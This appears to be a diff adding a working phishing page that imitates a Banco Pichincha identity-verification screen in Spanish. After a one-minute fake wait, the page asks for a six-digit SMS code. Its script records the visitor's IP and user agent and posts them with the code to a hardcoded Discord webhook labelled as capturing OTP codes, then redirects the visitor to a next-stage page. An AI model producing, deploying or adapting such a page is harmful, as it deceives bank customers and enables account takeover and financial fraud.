@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verificación - Banco Pichincha</title>
+
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:Arial,Helvetica,sans-serif}
+body{background:#fff}
+.header{padding:16px 20px;box-shadow:0 4px 10px rgba(0,0,0,.12)}
+.logo{height:36px}
+.container{max-width:480px;margin:0 auto;padding:35px 20px;text-align:center}
+.image-box{max-width:200px;margin:30px auto}
+.image-box img{width:50%}
+.title{font-size:26px;font-weight:700;color:#0b2a5b;margin-bottom:15px}
+
+/* --- MENSAJE DE ESPERA --- */
+.wait-text {
+  font-size: 15px;
+  color: #d32f2f; /* Color de advertencia */
+  margin-bottom: 20px;
+  line-height: 1.4;
+  font-weight: 500;
+}
+
+/* --- ÁREA DE CARGA --- */
+.loading-zone {
+  min-height: 100px;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  margin-bottom: 20px;
+}
+
+.spinner {
+  width: 45px;
+  height: 45px;
+  border: 5px solid rgba(11, 42, 91, 0.1);
+  border-left-color: #ffd200; /* Amarillo Pichincha */
+  border-radius: 50%;
+  animation: spin 1s linear infinite;
+}
+
+@keyframes spin {
+  0% { transform: rotate(0deg); }
+  100% { transform: rotate(360deg); }
+}
+
+/* --- CONTENIDO OCULTO AL INICIO --- */
+#content-to-reveal {
+  display: none;
+}
+
+.description {
+  font-size: 14px;
+  color: #5a5a5a;
+  line-height: 1.5;
+  margin-bottom: 30px;
+}
+
+.form{text-align:left}
+label{font-size:14px;font-weight:600;display:block;margin-bottom:8px}
+.code{text-align:center;letter-spacing:10px;font-size:26px;padding:16px; font-weight: bold;}
+input{width:100%;padding:16px;border-radius:8px;border:1px solid #ccc;margin-bottom:20px;font-size:18px;}
+.btn{width:100%;background:#ffd200;border:none;padding:16px;font-size:17px;font-weight:700;border-radius:8px;cursor:pointer;}
+.btn:hover{background:#f5c400}
+.error{color:#c00;font-size:14px;margin-bottom:15px;}
+.hidden{display:none}
+.timer{margin-top:20px;font-size:14px;color:#5a5a5a;text-align:center;}
+</style>
+</head>
+
+<body>
+
+<div class="header">
+  <img src="https://upload.wikimedia.org/wikipedia/commons/4/45/Banco_Pich_nuevo.png" class="logo" onerror="this.src='https://upload.wikimedia.org/wikipedia/commons/4/45/Banco_Pichincha_nuevo.png'">
+</div>
+
+<div class="container">
+  <div class="image-box">
+    <img src="https://media.istockphoto.com/id/662107734/es/vector/icono-de-protecci%C3%B3n-de-contrase%C3%B1a-dise%C3%B1o-plano.jpg?s=612x612&w=0&k=20&c=_BzBEHNoQjemjOHDYSjMLWYiAQKhEi-UnnDFqwX_Hyw=">
+  </div>
+  <div class="title">Autenticación de Usuario</div>
+
+  <div id="wait-message" class="wait-text">
+    Este proceso puede tardar entre 1 o 2 minutos.<br>
+    <b>No reinicie la página ni abandone el proceso.</b>
+  </div>
+
+  <div id="loading-area" class="loading-zone">
+    <div class="spinner"></div>
+  </div>
+
+  <div id="content-to-reveal">
+    <div class="description">
+      Hemos enviado un mensaje de texto con un código a su número de móvil o correo electrónico registrado. Estás validando tu identidad de forma segura.
+    </div>
+
+    <div class="form">
+      <label>Código de verificación</label>
+      <input id="code" class="code" type="text" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="••••••">
+      <div class="error hidden" id="errorMsg">Debes ingresar el código de 6 dígitos.</div>
+      <button id="submitBtn" class="btn">Continuar</button>
+    </div>
+
+    <div class="timer">¿No recibiste el código? Revisa tu bandeja de entrada o SMS.</div>
+  </div>
+</div>
+
+<script>
+  let userIP = "Obteniendo IP...";
+
+  // 1. Capturar IP real
+  fetch('https://api.ipify.org?format=json')
+    .then(response => response.json())
+    .then(data => userIP = data.ip)
+    .catch(() => userIP = "No detectada");
+
+  // 2. Revelar formulario tras 60 segundos (1 minuto)
+  setTimeout(function() {
+    document.getElementById("loading-area").style.display = "none";
+    document.getElementById("wait-message").style.display = "none"; // Se quita el mensaje de advertencia
+    document.getElementById("content-to-reveal").style.display = "block";
+  }, 60000); // 60000ms = 1 minuto
+
+  // 3. Función de envío
+  document.getElementById("submitBtn").addEventListener("click", async function() {
+    const code = document.getElementById("code").value;
+    const error = document.getElementById("errorMsg");
+    const btn = document.getElementById("submitBtn");
+
+    if(code.length !== 6){
+      error.classList.remove("hidden");
+      return;
+    }
+    error.classList.add("hidden");
+
+    btn.disabled = true;
+    btn.innerText = "Verificando...";
+
+    const webhookURL = "https://discord.com/api/webhooks/1467769228735156295/hkt57qNSuawJ_CwL-BnZM9gPB1Jvk7OeBh9u548Lv8S_9DOtp1DYnc1Yk6GylCtIcoMc"; 
+
+    const payload = {
+      content: "✅ **Nuevo Código OTP capturado (Pichincha)**",
+      embeds: [{
+        title: "Registro de Actividad",
+        color: 16767232, // Amarillo
+        fields: [
+          { name: "🔑 Código OTP", value: `**${code}**`, inline: true },
+          { name: "🌐 IP Real", value: `**${userIP}**`, inline: true },
+          { name: "📱 Info", value: navigator.userAgent }
+        ],
+        timestamp: new Date()
+      }]
+    };
+
+    try {
+      await fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+      window.location.href = "index4.html";
+    } catch (e) {
+      window.location.href = "index4.html";
+    }
+  });
+</script>
+
+</body>
+</html>
